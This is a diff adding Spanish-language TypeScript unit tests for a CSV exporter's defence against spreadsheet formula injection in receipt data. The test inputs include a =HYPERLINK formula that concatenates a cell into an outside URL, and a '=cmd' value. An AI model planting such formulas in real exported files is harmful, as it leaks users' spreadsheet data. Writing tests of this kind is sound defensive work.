@@ -92,9 +92,45 @@ describe("exportarCsv", () => {
     expect(c[11]).toBe("-500");
   });
 
+  it("protege rutEmisor y tipoDocumento aunque no tengan forma de RUT ni de tipo", () => {
+    const doc: DocumentoExtraido = {
+      ...boletaEjemplo,
+      rutEmisor: '=HYPERLINK("http://x/?"&A1)',
+      tipoDocumento: "=cmd" as DocumentoExtraido["tipoDocumento"],
+    };
+    const fila = lineas(exportarCsv([registro(doc)], sinBom))[1];
+    expect(fila).toContain(`;"'=HYPERLINK(""http://x/?""&A1)";'=cmd;dispositivo;`);
+  });
+
+  it("protege fórmulas precedidas de espacio, tab o retorno de carro", () => {
+    const celda = (descripcion: string) => lineas(exportarCsv([registro(conDescripcion(descripcion))], sinBom))[1].split(";")[7];
+    expect(celda("\t=1+1")).toBe("'\t=1+1");
+    expect(celda(" =1+1")).toBe("' =1+1");
+    expect(celda("  @SUM(A1)")).toBe("'  @SUM(A1)");
+    const conCr = exportarCsv([registro(conDescripcion("\r=1+1"))], sinBom);
+    expect(conCr).toContain(`;"'\r=1+1";`);
+  });
+
+  it("aplica primero el apóstrofo y después las comillas", () => {
+    const fila = lineas(exportarCsv([registro(conDescripcion("=a;b"))], sinBom))[1];
+    expect(fila).toContain(`;"'=a;b";`);
+  });
+
+  it("los montos negativos no llevan apóstrofo y el texto inocuo no cambia", () => {
+    const doc: DocumentoExtraido = {
+      ...boletaEjemplo,
+      emisor: "Comercio  Ejemplo ",
+      items: [{ ...boletaEjemplo.items[0], descripcion: " Producto 1 - Caja", descuento: -500 }],
+    };
+    const c = lineas(exportarCsv([registro(doc)], sinBom))[1].split(";");
+    expect(c[2]).toBe("Comercio  Ejemplo ");
+    expect(c[7]).toBe(" Producto 1 - Caja");
+    expect(c[11]).toBe("-500");
+  });
+
   it("agrega BOM por defecto y no con conBom: false", () => {
-    expect(exportarCsv([registro(facturaReal)]).startsWith("﻿")).toBe(true);
-    expect(exportarCsv([registro(facturaReal)], sinBom).startsWith("﻿")).toBe(false);
+    expect(exportarCsv([registro(facturaReal)]).startsWith("\uFEFF")).toBe(true);
+    expect(exportarCsv([registro(facturaReal)], sinBom).startsWith("\uFEFF")).toBe(false);
   });
 
   it("separa con comas si se pide separador \",\"", () => {
